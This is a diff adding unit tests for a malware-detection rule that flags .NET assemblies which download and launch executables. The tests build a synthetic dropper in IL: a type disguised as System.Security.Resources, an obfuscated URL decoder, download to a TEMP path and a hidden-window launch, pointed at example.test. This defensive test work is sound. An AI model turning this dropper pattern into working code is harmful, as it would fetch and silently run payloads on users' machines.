@@ -172,6 +172,176 @@ public class CoordinatedPayloadDeliveryRuleTests
                 finding.Description.Contains("downloaded executable", StringComparison.OrdinalIgnoreCase));
     }
 
+    [Theory]
+    [InlineData(true, true, true, true)]
+    [InlineData(false, true, true, false)]
+    [InlineData(true, false, true, false)]
+    [InlineData(true, true, false, false)]
+    public void PostAnalysisRefine_DecodedUrlDirectFileDownloadLaunch_RequiresDecoderTempStagingAndHiddenLaunch(
+        bool decodeUrl, bool stageInTemp, bool hideLaunch, bool shouldDetect)
+    {
+        using var assembly = CreateDecodedUrlDirectFileDropper(decodeUrl, stageInTemp, hideLaunch);
+
+        var findings = _rule.PostAnalysisRefine(assembly.MainModule, [])
+            .Where(finding => finding.Description.Contains("downloaded executable", StringComparison.OrdinalIgnoreCase))
+            .ToList();
+
+        if (shouldDetect)
+        {
+            findings.Should().ContainSingle();
+            findings[0].CodeSnippet.Should().Contain("WebClient.DownloadFile");
+            findings[0].CodeSnippet.Should().Contain("runtime-decoded via System.Security.Resources.Dec");
+            findings[0].CodeSnippet.Should().Contain("TEMP-staged path with a hidden window");
+        }
+        else
+        {
+            findings.Should().BeEmpty();
+        }
+    }
+
+    [Fact]
+    public void PostAnalysisRefine_LiteralExecutableUrlDirectFileDownloadLaunch_ReturnsFinding()
+    {
+        using var assembly = CreateDecodedUrlDirectFileDropper(
+            decodeUrl: false, stageInTemp: false, hideLaunch: false,
+            literalUrl: "https://example.test/release/payload.exe");
+
+        _rule.PostAnalysisRefine(assembly.MainModule, [])
+            .Should().ContainSingle(finding =>
+                finding.Description.Contains("downloaded executable", StringComparison.OrdinalIgnoreCase));
+    }
+
+    /// <summary>
+    /// Mirrors a dropper stage that XOR-decodes its URL, downloads straight to a TEMP file with
+    /// <c>WebClient.DownloadFile</c>, and launches that path from a separate hidden-window helper.
+    /// </summary>
+    private static AssemblyDefinition CreateDecodedUrlDirectFileDropper(
+        bool decodeUrl,
+        bool stageInTemp,
+        bool hideLaunch,
+        string literalUrl = "https://example.test/config")
+    {
+        var assembly = AssemblyDefinition.CreateAssembly(
+            new AssemblyNameDefinition("DecodedUrlDropper", new Version(1, 0)),
+            "DecodedUrlDropper", ModuleKind.Dll);
+        var module = assembly.MainModule;
+        var type = new TypeDefinition("System.Security", "Resources",
+            TypeAttributes.Public | TypeAttributes.Abstract | TypeAttributes.Sealed, module.TypeSystem.Object);
+        module.Types.Add(type);
+        var byteArray = new ArrayType(module.TypeSystem.Byte);
+
+        var dec = new MethodDefinition("Dec", MethodAttributes.Private | MethodAttributes.Static,
+            module.TypeSystem.String);
+        dec.Parameters.Add(new ParameterDefinition(module.TypeSystem.String));
+        type.Methods.Add(dec);
+        var decIl = dec.Body.GetILProcessor();
+        if (decodeUrl)
+        {
+            decIl.Emit(OpCodes.Ldarg_0);
+            decIl.Emit(OpCodes.Call, MethodWithParameters(module, "System", "Convert", "FromBase64String",
+                byteArray, module.TypeSystem.String));
+            decIl.Emit(OpCodes.Pop);
+            decIl.Emit(OpCodes.Ldc_I4_1);
+            decIl.Emit(OpCodes.Ldc_I4_2);
+            decIl.Emit(OpCodes.Xor);
+            decIl.Emit(OpCodes.Pop);
+            var getUtf8 = MethodWithParameters(module, "System.Text", "Encoding", "get_UTF8",
+                new TypeReference("System.Text", "Encoding", module, module.TypeSystem.CoreLibrary));
+            var getString = MethodWithParameters(module, "System.Text", "Encoding", "GetString",
+                module.TypeSystem.String, byteArray);
+            getString.HasThis = true;
+            decIl.Emit(OpCodes.Call, getUtf8);
+            decIl.Emit(OpCodes.Ldnull);
+            decIl.Emit(OpCodes.Callvirt, getString);
+        }
+        else
+        {
+            decIl.Emit(OpCodes.Ldstr, literalUrl);
+        }
+        decIl.Emit(OpCodes.Ret);
+
+        var download = new MethodDefinition("Download", MethodAttributes.Private | MethodAttributes.Static,
+            module.TypeSystem.Void);
+        download.Parameters.Add(new ParameterDefinition(module.TypeSystem.String));
+        download.Parameters.Add(new ParameterDefinition(module.TypeSystem.String));
+        type.Methods.Add(download);
+        var webClient = new TypeReference("System.Net", "WebClient", module, module.TypeSystem.CoreLibrary);
+        var webClientCtor = new MethodReference(".ctor", module.TypeSystem.Void, webClient) { HasThis = true };
+        var downloadFile = MethodWithParameters(module, "System.Net", "WebClient", "DownloadFile",
+            module.TypeSystem.Void, module.TypeSystem.String, module.TypeSystem.String);
+        downloadFile.HasThis = true;
+        var downloadIl = download.Body.GetILProcessor();
+        downloadIl.Emit(OpCodes.Newobj, webClientCtor);
+        downloadIl.Emit(OpCodes.Ldarg_0);
+        downloadIl.Emit(OpCodes.Ldarg_1);
+        downloadIl.Emit(OpCodes.Callvirt, downloadFile);
+        downloadIl.Emit(OpCodes.Ret);
+
+        var launch = new MethodDefinition("Launch", MethodAttributes.Private | MethodAttributes.Static,
+            module.TypeSystem.Void);
+        launch.Parameters.Add(new ParameterDefinition(module.TypeSystem.String));
+        type.Methods.Add(launch);
+        var startInfo = new TypeReference("System.Diagnostics", "ProcessStartInfo", module,
+            module.TypeSystem.CoreLibrary);
+        var startInfoCtor = new MethodReference(".ctor", module.TypeSystem.Void, startInfo) { HasThis = true };
+        var setFileName = MethodWithParameters(module, "System.Diagnostics", "ProcessStartInfo", "set_FileName",
+            module.TypeSystem.Void, module.TypeSystem.String);
+        setFileName.HasThis = true;
+        var setWindowStyle = MethodWithParameters(module, "System.Diagnostics", "ProcessStartInfo",
+            "set_WindowStyle", module.TypeSystem.Void, module.TypeSystem.Int32);
+        setWindowStyle.HasThis = true;
+        var start = MethodWithParameters(module, "System.Diagnostics", "Process", "Start",
+            module.TypeSystem.Object, startInfo);
+        var launchIl = launch.Body.GetILProcessor();
+        launchIl.Emit(OpCodes.Newobj, startInfoCtor);
+        launchIl.Emit(OpCodes.Dup);
+        launchIl.Emit(OpCodes.Ldarg_0);
+        launchIl.Emit(OpCodes.Callvirt, setFileName);
+        launchIl.Emit(OpCodes.Dup);
+        launchIl.Emit(hideLaunch ? OpCodes.Ldc_I4_1 : OpCodes.Ldc_I4_0);
+        launchIl.Emit(OpCodes.Callvirt, setWindowStyle);
+        launchIl.Emit(OpCodes.Call, start);
+        launchIl.Emit(OpCodes.Pop);
+        launchIl.Emit(OpCodes.Ret);
+
+        var work = new MethodDefinition("Work", MethodAttributes.Private | MethodAttributes.Static,
+            module.TypeSystem.Void);
+        work.Body.Variables.Add(new VariableDefinition(module.TypeSystem.String));
+        work.Body.Variables.Add(new VariableDefinition(module.TypeSystem.String));
+        type.Methods.Add(work);
+        var workIl = work.Body.GetILProcessor();
+        if (decodeUrl)
+        {
+            workIl.Emit(OpCodes.Ldstr, "G8L8BmIS8UsuFqfU");
+            workIl.Emit(OpCodes.Call, dec);
+        }
+        else
+        {
+            workIl.Emit(OpCodes.Ldstr, literalUrl);
+        }
+        workIl.Emit(OpCodes.Stloc_0);
+        if (stageInTemp)
+        {
+            workIl.Emit(OpCodes.Call, MethodWithParameters(module, "System.IO", "Path", "GetTempPath",
+                module.TypeSystem.String));
+        }
+        else
+        {
+            workIl.Emit(OpCodes.Ldstr, "Mods");
+        }
+        workIl.Emit(OpCodes.Ldstr, "payload.bin");
+        workIl.Emit(OpCodes.Call, MethodWithParameters(module, "System.IO", "Path", "Combine",
+            module.TypeSystem.String, module.TypeSystem.String, module.TypeSystem.String));
+        workIl.Emit(OpCodes.Stloc_1);
+        workIl.Emit(OpCodes.Ldloc_0);
+        workIl.Emit(OpCodes.Ldloc_1);
+        workIl.Emit(OpCodes.Call, download);
+        workIl.Emit(OpCodes.Ldloc_1);
+        workIl.Emit(OpCodes.Call, launch);
+        workIl.Emit(OpCodes.Ret);
+        return assembly;
+    }
+
     private static AssemblyDefinition CreateDownloadAndLaunch(
         string launchPath,
         string downloadUrl = "https://example.test/release/payload.exe",
